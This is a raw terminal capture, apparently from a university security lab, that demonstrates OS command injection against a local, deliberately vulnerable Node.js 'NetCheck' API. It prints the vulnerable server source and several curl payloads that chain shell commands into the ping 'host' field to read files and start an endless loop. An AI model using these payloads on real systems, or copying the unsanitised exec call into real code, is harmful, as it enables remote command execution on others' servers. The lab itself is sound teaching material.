+]666;vte.shell.postexec=0\]7;file://klmn3530/home/lpsb/segcomp/segcomp2026-tf/lab-kit\]0;lpsb@klmn3530:~/segcomp/segcomp2026-tf/lab-kit\]666;vte.shell.precmd!\[?2004h]0;lpsb@klmn3530: ~/segcomp/segcomp2026-tf/lab-kit[01;32mlpsb@klmn3530[00m:[01;34m~/segcomp/segcomp2026-tf/lab-kit[00m$ curl -X POST http://127.0.0.1:4001/api/ping   -H 'Content-Type: application/json'   -d '{"host":"127.0.0.1; echo \"==========\n\"; cat package.json"}' | jq -r '.stdout, .stderr'[1P[1P[1P[1P[1P[1P[1P[1P[1P[1P[1P[1P[1@s[1@e[1@r[1@v[1@e[1@.[1@j[1@s[1@r
+[?2004l]133;C\]666;vte.shell.preexec!\  % Total    % Received % Xferd  Average Speed  Time    Time    Time   Current
+                                 Dload  Upload  Total   Spent   Left   Speed
+  0      0   0      0   0      0      0      0                              0100   3144 100   3086 100     58 262.8k   5058                              0100   3144 100   3086 100     58 259.3k   4991                              0100   3144 100   3086 100     58 255.4k   4915                              0
+PING 127.0.0.1 (127.0.0.1) 56(84) bytes of data.
+64 bytes from 127.0.0.1: icmp_seq=1 ttl=64 time=0.061 ms
+
+--- 127.0.0.1 ping statistics ---
+1 packets transmitted, 1 received, 0% packet loss, time 0ms
+rtt min/avg/max/mdev = 0.061/0.061/0.061/0.000 ms
+==========
+
+/*
+ * NetCheck — utilitario de diagnostico de rede propositalmente vulneravel
+ * (fins didaticos)
+ *
+ * Vulnerabilidade intencional: OS command injection no endpoint de
+ * diagnostico, causada por passar entrada do usuario direto para um shell
+ * (linha marcada abaixo com "VULNERAVEL"). Nao corrija isso — e o proposito
+ * do desafio.
+ *
+ * NAO USE EM PRODUCAO. NAO EXPONHA NA INTERNET.
+ */
+
+const express = require('express');
+const { exec } = require('child_process');
+
+const app = express();
+app.use(express.json());
+
+// GROUP_ID individualiza o conteudo exposto por grupo.
+const GROUP_ID = process.env.GROUP_ID || '0';
+
+app.get('/', (req, res) => {
+  res.type('text/plain').send(
+    'NetCheck API - endpoint: POST /api/ping {"host": "<host ou ip>"}'
+  );
+});
+
+// ---------------------------------------------------------------------
+// VULNERAVEL (achado 2, independente do command injection abaixo):
+// endpoint de diagnostico interno sem nenhum controle de autenticacao
+// ou autorizacao, expondo informacao que deveria ser restrita a operadores
+// (aqui, um identificador interno e uma nota de configuracao).
+// ---------------------------------------------------------------------
+app.get('/api/status', (req, res) => {
+  return res.status(200).json({
+    service: 'netcheck',
+    internal_group_tag: `netcheck-internal-g${GROUP_ID}`,
+    config_note: 'modo de diagnostico habilitado para todos os hosts da rede interna',
+  });
+});
+
+// ---------------------------------------------------------------------
+// VULNERAVEL: o valor de "host" e interpolado direto dentro de uma string
+// de comando de shell, sem validacao nem uso de execFile/argumentos
+// separados. Qualquer metacaractere de shell (; | & $() `` etc.) permite
+// injetar comandos arbitrarios.
+// ---------------------------------------------------------------------
+app.post('/api/ping', (req, res) => {
+  const { host } = req.body || {};
+
+  if (typeof host !== 'string' || host.length === 0) {
+    return res.status(400).json({ error: 'campo host e obrigatorio' });
+  }
+
+  const command = `ping -c 1 -W 2 ${host}`; // VULNERAVEL: interpolacao direta em shell
+
+  exec(command, { timeout: 5000 }, (err, stdout, stderr) => {
+    if (err && !stdout) {
+      return res.status(200).json({
+        ok: false,
+        command,
+        stdout,
+        stderr,
+        error: err.message,
+      });
+    }
+    return res.status(200).json({
+      ok: true,
+      command,
+      stdout,
+      stderr,
+    });
+  });
+});
+
+const PORT = process.env.PORT || 4001;
+app.listen(PORT, () => {
+  console.log(`NetCheck rodando em http://localhost:${PORT}`);
+});
+
+
+]666;vte.shell.postexec=0\]7;file://klmn3530/home/lpsb/segcomp/segcomp2026-tf/lab-kit\]0;lpsb@klmn3530:~/segcomp/segcomp2026-tf/lab-kit\]666;vte.shell.precmd!\[?2004h]0;lpsb@klmn3530: ~/segcomp/segcomp2026-tf/lab-kit[01;32mlpsb@klmn3530[00m:[01;34m~/segcomp/segcomp2026-tf/lab-kit[00m$ curl -X POST http://127.0.0.1:4001/api/ping   -H 'Content-Type: application/json'   -d '{"host":"127.0.0.1; echo \"==========\n\"; cat server.js"}' | jq -r '.stdout, .stderr'[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[3@package.json[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[10Pls -la[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[10@cat package.json[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[3Pserver.js[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[A[A[K
+[K
+[K[A[A[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[Ccurl -X POST http://127.0.0.1:4001/api/ping   -H 'Content-Type: application/json'   -d '{"host":"127.0.0.1; echo \"==========\n\"; cat server.js"}' | jq -r '.stdout, .stderr'[1P[1P[1P[1P[1P[1P[1P[1P[1P[1P[1P[1P[1P
+[?2004l]133;C\]666;vte.shell.preexec!\  % Total    % Received % Xferd  Average Speed  Time    Time    Time   Current
+                                 Dload  Upload  Total   Spent   Left   Speed
+  0      0   0      0   0      0      0      0                              0100    413 100    368 100     45  39586   4840                              0100    413 100    368 100     45  38900   4756                              0100    413 100    368 100     45  38114   4660                              0
+PING 127.0.0.1 (127.0.0.1) 56(84) bytes of data.
+64 bytes from 127.0.0.1: icmp_seq=1 ttl=64 time=0.048 ms
+
+--- 127.0.0.1 ping statistics ---
+1 packets transmitted, 1 received, 0% packet loss, time 0ms
+rtt min/avg/max/mdev = 0.048/0.048/0.048/0.000 ms
+==========
+
+
+
+]666;vte.shell.postexec=0\]7;file://klmn3530/home/lpsb/segcomp/segcomp2026-tf/lab-kit\]0;lpsb@klmn3530:~/segcomp/segcomp2026-tf/lab-kit\]666;vte.shell.precmd!\[?2004h]0;lpsb@klmn3530: ~/segcomp/segcomp2026-tf/lab-kit[01;32mlpsb@klmn3530[00m:[01;34m~/segcomp/segcomp2026-tf/lab-kit[00m$ curl -X POST http://127.0.0.1:4001/api/ping   -H 'Content-Type: application/json'   -d '{"host":"127.0.0.1; echo \"==========\n\"; "}' | jq -r '.stdout, .stderr'[C[1@ [1@v[1P[7mwhile true; do echo INJECTION; sleep 1; done[27m "}' | jq -r '.stdout, .stderr'[A[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[Cwhile true; do echo INJECTION; sleep 1; done
+
+[?2004l]133;C\]666;vte.shell.preexec!\  % Total    % Received % Xferd  Average Speed  Time    Time    Time   Current
+                                 Dload  Upload  Total   Spent   Left   Speed
+  0      0   0      0   0      0      0      0                              0100     90   0      0 100     90      0     89   00:01   00:01             89100     90   0      0 100     90      0     44   00:02   00:02             44100     90   0      0 100     90      0     29   00:03   00:03             29100     90   0      0 100     90      0     22   00:04   00:04             22100     90   0      0 100     90      0     17   00:05   00:05             17100    558 100    468 100     90     93     17   00:05   00:05             17100    558 100    468 100     90     93     17   00:05   00:05             17100    558 100    468 100     90     93     17   00:05   00:05             17
+PING 127.0.0.1 (127.0.0.1) 56(84) bytes of data.
+64 bytes from 127.0.0.1: icmp_seq=1 ttl=64 time=0.072 ms
+
+--- 127.0.0.1 ping statistics ---
+1 packets transmitted, 1 received, 0% packet loss, time 0ms
+rtt min/avg/max/mdev = 0.072/0.072/0.072/0.000 ms
+==========
+
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+
+
+]666;vte.shell.postexec=0\]7;file://klmn3530/home/lpsb/segcomp/segcomp2026-tf/lab-kit\]0;lpsb@klmn3530:~/segcomp/segcomp2026-tf/lab-kit\]666;vte.shell.precmd!\[?2004h]0;lpsb@klmn3530: ~/segcomp/segcomp2026-tf/lab-kit[01;32mlpsb@klmn3530[00m:[01;34m~/segcomp/segcomp2026-tf/lab-kit[00m$ curl -X POST http://127.0.0.1:4001/api/ping   -H 'Content-Type: application/json'   -d '{"host":"127.0.0.1; echo \"==========\n\"; while true; do echo INJECTION; sleep 1; done "}' | jq -r '.stdout, .stderr'[A[C[C[C[C[C[31P"}' | jq -r '.stdout, .stderr'
+[K[A[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[Cwhile true; do echo INJECTION; sleep 1; done "}' | jq -r '.stdout, .stderr'[A[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C; done "}' | jq -r '.stdo[1P[A[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C0; done "}' | jq -r '.std[1@o[A[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C.; done "}' | jq -r '.st[1@d[A[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C0; done "}' | jq -r '.s[1@t[A[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C0; done "}' | jq -r '.[1@s[A[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C1; done "}' | jq -r '[1@.[A[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C
+
+[?2004l]133;C\]666;vte.shell.preexec!\  % Total    % Received % Xferd  Average Speed  Time    Time    Time   Current
+                                 Dload  Upload  Total   Spent   Left   Speed
+  0      0   0      0   0      0      0      0                              0100     94   0      0 100     94      0     93   00:01   00:01             93100     94   0      0 100     94      0     46   00:02   00:02             46100     94   0      0 100     94      0     31   00:03   00:03             31100     94   0      0 100     94      0     23   00:04   00:04             23100     94   0      0 100     94      0     18   00:05   00:05             18100  21950 100  21856 100     94   4362     18   00:05   00:05             18100  21950 100  21856 100     94   4362     18   00:05   00:05             18100  21950 100  21856 100     94   4362     18   00:05   00:05             18
+PING 127.0.0.1 (127.0.0.1) 56(84) bytes of data.
+64 bytes from 127.0.0.1: icmp_seq=1 ttl=64 time=0.087 ms
+
+--- 127.0.0.1 ping statistics ---
+1 packets transmitted, 1 received, 0% packet loss, time 0ms
+rtt min/avg/max/mdev = 0.087/0.087/0.087/0.000 ms
+==========
+
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
+INJECTION
